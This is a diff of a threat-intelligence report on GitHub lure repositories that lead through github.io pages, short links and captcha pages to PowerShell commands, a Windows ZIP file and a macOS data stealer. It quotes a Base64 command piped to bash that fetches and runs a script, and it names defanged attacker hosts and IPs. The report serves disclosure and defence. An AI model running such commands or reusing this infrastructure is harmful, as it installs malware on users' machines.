@@ -8,9 +8,9 @@ The GitHub repositories in this case appear to offer a free copy of paid softwar
 
 A scanner that looks only for commands in the README would probably miss these repositories, and on 2026-12-27 the indicator list had 4,274 of them.
 
-![hand\-drawn diagram of two routes from a github repository to a download host\, a zip file and a macos data stealer](images/8b6d03e44e7b.png)
+![hand\-drawn diagram of two routes from a github repository to download hosts\, a script host\, a zip file and a macos data stealer](images/6ef38e1340f4.png)
 
-*The two routes as the pages\, scripts and code describe them\. The command on the December hosts was not seen\, and no stealer server was contacted*
+*The two routes as the pages\, scripts and code describe them\. Of the December hosts only verify\-node\[\.\]cc has a recorded command\. No stealer server was contacted*
 
 ## The lure
 
@@ -32,7 +32,7 @@ On this route the link in the README goes to a `github.io` page on the same acco
 
 *GitHub Pages site of a lure repository on 2026\-11\-29\, with a grey box over the account name\. The picture does not show the host it leads to*
 
-On the earlier repositories, this page sets `activation-gateway[.]com` or `activation-gateway[.]cc` as its download address. A much larger group from December uses five newer hosts and is described under Infrastructure.
+On the earlier repositories, in November, this page set `activation-gateway[.]com` or `activation-gateway[.]cc` as its download address. A much larger group from December uses five newer hosts and is described under Infrastructure.
 
 ## Short links
 
@@ -52,9 +52,9 @@ echo "Installing..." && echo 'ZWNobyAi[...]RvbmUhIg==' | base64 -d | bash && ech
 
 The quoted part is Base64, a way to write any text with plain letters and digits. Decoded, it is a second command, and `bash` runs it at once.
 
-![cyberchef with a base64 step\, the encoded input and the decoded curl command](images/28fd4c2ddf71.png)
+![cyberchef with a base64 step\, the encoded input and the decoded curl command](images/4eea9234ed3b.png)
 
-*The encoded text from the macOS page\, decoded in CyberChef\. The second step only defangs the address\, which is marked in the output*
+*The Base64 text from the macOS page\, partly covered here\, decoded in CyberChef\. The second step only defangs the address\, which is marked in the output*
 
 The decoded command downloads a script from `toolset17[.]tools` and runs it, and on 2026-12-07 that script was a single line:
 
@@ -98,23 +98,23 @@ All four names were registered between 2026-10-30 and 2026-11-26. On 2026-12-11 
 
 ### December
 
-Five more download hosts appeared in December 2026. `verify-node[.]cc`, `verify-unlock[.]cc`, `bot-protect[.]cc` and `verify-security[.]cc` were registered through NameSilo, and no registrar was recorded for `verify-js[.]cc`. The page files of the December repositories carry an encoded script that opens a page on one of the five hosts. In the files read for the first three of these hosts, it covers the page with a screen that asks you to copy a PowerShell command.
+Five more hosts appeared in December 2026, all registered through NameSilo. `verify-node[.]cc`, `verify-unlock[.]cc`, `bot-protect[.]cc`, `verify-security[.]cc` and `verify-js[.]cc` show a page with a human check or a captcha. The page files of the December repositories carry an encoded script that opened a page on one of the five hosts when it was first read. In the files read for the first three of these hosts, it covers the page with a screen that asks you to copy a PowerShell command.
 
-| Host | Registered | December repositories recorded for it on 2026-12-27 |
+| Host | Registered | December repositories whose page opened it when last read, counted on 2026-12-27 |
 |---|---|---|
 | `verify-node[.]cc` | 2026-12-09 | 2,169 |
-| `verify-unlock[.]cc` | 2026-12-15 | 1,175 |
+| `verify-unlock[.]cc` | 2026-12-15 | 314 |
 | `bot-protect[.]cc` | 2026-12-09 | 744 |
-| `verify-security[.]cc` | 2026-12-25 | 82 |
-| `verify-js[.]cc` | not recorded | 87 |
+| `verify-security[.]cc` | 2026-12-25 | 0 |
+| `verify-js[.]cc` | 2026-12-25 | 1,030 |
 
-On 2026-12-26, the pages of 952 repositories that were already in the list, 9 of them recorded in November, opened `verify-js[.]cc`, and each had opened another host when it was added.
+On 2026-12-26, the pages of 952 repositories that were already in the list opened `verify-js[.]cc`. When they were added, 861 of them had opened `verify-unlock[.]cc`, 82 `verify-security[.]cc` and 9, all recorded in November, `activation-gateway[.]com` or `activation-gateway[.]cc`. The table counts the 943 from December under `verify-js[.]cc`.
 
 Three more repositories in the list took another way. In November their pages opened `unlock-tool[.]cc` and then `activation-gateway[.]com`, and since 2026-12-04 they open `cmd[.]bot-checker[.]cc`. They are not counted in the table.
 
-![flow chart from 4\,257 repositories to five hosts](images/2041a3cf0f75.png)
+![flow chart from 4\,257 repositories to four hosts](images/4d60d2558393.png)
 
-*The December repositories by the host recorded for their page\, counted on 2026\-12\-27*
+*The December repositories by the host their page opened when it was last read\, counted on 2026\-12\-27*
 
 On `verify-node[.]cc`, `verify-unlock[.]cc` and `bot-protect[.]cc` the page asks you to verify before a command is unlocked. When I loaded them, `verify-unlock[.]cc` and `verify-node[.]cc` answered from the same server address with the same human check. Public scans from two different days show one template on both, with another brand on the check box, and a different template on `bot-protect[.]cc`.
 
@@ -131,13 +131,23 @@ page.ip:"51.161.177[.]225"
 
 On 2026-12-22 the searches showed both names on both addresses. `bot-protect[.]cc` was behind an anti-bot check, and a scan of 2026-12-21 shows it on `185.7.214[.]205`. Earlier, on 2026-12-12, public scans had both `bot-protect[.]cc` and `verify-node[.]cc` on `85.193.69[.]72`. Unrelated names use these last two addresses too, so an address alone is a weak match.
 
-On 2026-12-22 `bot-protect[.]cc` used the name servers `onyx[.]limerence[.]at` and `willow[.]limerence[.]at`, which hosts in [encrypted-powershell-kit](../encrypted-powershell-kit/) also used. It is not known whether these name servers belong to a provider or to the actor.
+On 2026-12-22 `bot-protect[.]cc` used the name servers `onyx[.]limerence[.]at` and `willow[.]limerence[.]at`, which hosts in [encrypted-powershell-kit](../encrypted-powershell-kit/) also used. Hosts of both cases also answered from `185.7.214[.]205` and `85.193.69[.]72`, which unrelated names use too, so the name servers may belong to a shared protection service. Their owner is not recorded.
 
-A load of `verify-js[.]cc` in an isolated machine on 2026-12-26 answered with a captcha page from `51.254.208[.]172`, the server address that `verify-unlock[.]cc` and `verify-node[.]cc` answered from. Public scans of 2026-12-25 show `verify-security[.]cc` there too, with the same captcha script and logo as `verify-node[.]cc` and `verify-unlock[.]cc`, and later that day the name no longer resolved. Neither its page nor a command behind it was seen. Unrelated names answer from this address too, so the address alone is a weak match.
+A load of `verify-js[.]cc` in an isolated machine on 2026-12-26 answered with a captcha page from `51.254.208[.]172`, the server address that `verify-unlock[.]cc` and `verify-node[.]cc` answered from. Three public scans of 2026-12-25 show the page of `verify-security[.]cc` there too, with the same captcha script and logo as `verify-node[.]cc` and `verify-unlock[.]cc`, and later that day the name no longer resolved. Unrelated names answer from this address too, so the address alone is a weak match.
+
+### The command
+
+A public scan of 2026-12-19 recorded what `verify-node[.]cc` hands out. The page asked `api[.]verify-node[.]cc` and got two commands back, one for PowerShell and one for the Windows command prompt that starts PowerShell. Both download a script from `tunnelfiles[.]sbs/update/v3` and run it in memory.
+
+`tunnelfiles[.]sbs` was registered on 2026-12-17 and is a script host of the case [fake-github-install-pages](../fake-github-install-pages/), so on that day the check page of this case handed people on to a host of that one. The script it served then was not recorded. Of five public scans of the address, from 2026-12-17 to 2026-12-21, three got the short decoy page that a second visitor gets and two got no answer.
+
+The two gateway hosts from November also led to script hosts of [fake-github-install-pages](../fake-github-install-pages/). In a scan of 2026-11-17 the page on `activation-gateway[.]cc` showed a command that names `cdn[.]gateway-activation[.]cc`. By 2026-12-02 `activation-gateway[.]com` forwarded to `activation-full[.]cc`, where the command named `tunnel-release[.]sbs`, and on 2026-12-11 it named `tunnel-release[.]lol`.
+
+The public scans I read hold no command for `verify-unlock[.]cc`, `verify-security[.]cc`, `verify-js[.]cc`, `bot-protect[.]cc` or `cmd[.]bot-checker[.]cc`. The pages of the first three run nearly the same script as the one on `verify-node[.]cc`, each asking its own `api` address for the command. They may lead to the same script hosts, but a copied page would look the same. The other two use another template, and where they lead is not known.
 
 ### Accounts
 
-The 4,257 December repositories belong to 4,237 accounts, so nearly every account has only one of them. For 1,138 of the accounts the creation date is recorded, from repositories added to the list between 2026-12-24 and 2026-12-27, and 763 of those accounts are from before 2026, while the four hosts with a recorded registration date were registered in December 2026.
+The 4,257 December repositories belong to 4,237 accounts, so nearly every account has only one of them. For 1,138 of the accounts the creation date is recorded, from repositories added to the list between 2026-12-24 and 2026-12-27, and 763 of those accounts are from before 2026, while all five hosts were registered in December 2026.
 
 ![bar chart of account creation years from 2013 to 2026\, highest in 2026 with 375](images/729b2863dedf.png)
 
@@ -173,8 +183,8 @@ On 2026-12-17, 13 of the 14 repositories recorded in November were online, with 
 
 1. The repository offers paid software or a game trainer, and its README has a link and no command.
 2. On the first route the link opens a `github.io` page on the same account.
-3. That page leads to a download host, and the names changed within days in November.
-4. The December hosts put a human check or a captcha in front, and no PowerShell command behind it was seen.
+3. That page leads to a download host, and the names changed within days in November. Public scans of the two gateway hosts show that they also led to a command.
+4. The December hosts put a human check or a captcha in front. On 2026-12-19 `verify-node[.]cc` handed out a command that fetches a script from `tunnelfiles[.]sbs`, a script host of [fake-github-install-pages](../fake-github-install-pages/).
 5. On the second route a `share.google` link and a `telegra.ph` page lead to a ZIP file for Windows or a Terminal command for macOS.
 6. The macOS command downloads a script from `toolset17[.]tools`, and the script downloads and starts the data stealer.
 
@@ -186,7 +196,7 @@ The first four rows come from the repositories, pages and ZIP file list recorded
 
 | Behaviour | Where to look | What it looks like |
 |---|---|---|
-| A software or trainer README with no command that links to a page on the same account | The GitHub repository README | A link to the account's own `github.io` page, which sets `activation-gateway[.]com` or `activation-gateway[.]cc` as its download address |
+| A software or trainer README with no command that links to a page on the same account | The GitHub repository README | A link to the account's own `github.io` page, which in November set `activation-gateway[.]com` or `activation-gateway[.]cc` as its download address |
 | A README that sends you through a short link | The GitHub repository README | A `share.google` short link that leads to a `telegra.ph` page and then to a ZIP file of about 100 MB on GitLab |
 | A ZIP file from the share-link route | The file list of the downloaded ZIP | One Windows program, two text files and one other large file |
 | A macOS command offered on the share-link route | The macOS page linked from the `telegra.ph` page | A command that downloads a script from `toolset17[.]tools`, which downloads a program and starts it |
@@ -205,28 +215,33 @@ The first four rows come from the repositories, pages and ZIP file list recorded
 - If you use a Ledger wallet, do not trust the Ledger app on that Mac, since the program can replace it.
 - Treat the Mac as compromised, because the program downloads a second program and adds a startup entry.
 
+**If you ran the PowerShell command**
+
+- Take the computer off the network and follow the steps in [fake-github-install-pages](../fake-github-install-pages/). The script behind the command was not recorded, so there is no list of files to look for.
+
 **If you downloaded the ZIP file**
 
 - Delete it without opening it, and do not run the Windows program inside it.
 
 **For defenders**
 
-- Block the hosts in the indicator list and search for past connections to them, including the four servers from the stealer's configuration. A connection to a host with the role "host with the same page" does not by itself show that a computer was infected.
+- Block the hosts in the indicator list and search for past connections to them, including the four servers from the stealer's configuration. A connection to a host with the role "host with the same page" does not by itself show that a computer was infected. The script hosts named in the recorded commands are in the list of [fake-github-install-pages](../fake-github-install-pages/), so block those as well.
 - Treat a free software or trainer repository whose README links to a `github.io` page or a `share.google` short link as a warning sign, because a check that looks only for commands in the README would probably miss it.
-- Treat a page that asks people to paste a command into a Mac terminal to get free software as a warning sign, and tell users the same.
+- Treat a page that asks people to paste a command into PowerShell, the Windows command prompt or a Mac terminal to get free software as a warning sign, and tell users the same.
 
 ## Unknowns
 
 Nothing was installed or run for this case, and the ZIP file was not unpacked. The macOS program was read without running it, so none of its behaviour was observed, and the code that would copy Discord or wallet data was not read. None of the four stealer servers was contacted.
 
-For the December group I read the page files on GitHub, and neither the command that follows the human check nor any malware file was seen, so what these five hosts deliver is not known. The pictures of the lure pages do not show where each page led.
+For the December group I read the page files on GitHub and public scans of the check pages. A command was recorded only for `verify-node[.]cc`, and neither the script it fetches nor any malware file was seen, so what these five hosts deliver in the end is not known. The pictures of the lure pages do not show where each page led.
 
-This case is separate from [windows-defender-cc-lure-repos](../windows-defender-cc-lure-repos/) because the route to the download is different. It does not claim that one operator runs both these repositories and the README-command lures, and it is not attributed to anybody.
+This case is separate from [windows-defender-cc-lure-repos](../windows-defender-cc-lure-repos/) because the route to the download is different. It does not claim that one operator runs both these repositories and the README-command lures, and it is not attributed to anybody. The step from `verify-node[.]cc` to [fake-github-install-pages](../fake-github-install-pages/) was recorded on one day, and it does not show who runs either part.
 
 ## Notes
 
-- The `linked_to` column of `indicators.csv` gives, for each repository where it was recorded, the host its page led to when it was looked at.
-- The registration dates of the download hosts are listed with each host.
+- The `linked_to` column of `indicators.csv` gives, for each repository where it was recorded, the host its page led to when it was last looked at.
+- The five December hosts have the role "lure page download host" because the lure pages open them. The one recorded command fetches its script from another host.
+- The registration dates of the download hosts are listed with each host, except for `verify-js[.]cc`, whose date stands in the table under December.
 - The four servers from the macOS program are listed as kit evidence, and they do not show who runs the repositories.
 - The rows with the role "host with the same page" are also kit evidence, and they rest only on the page match described under Infrastructure.
 
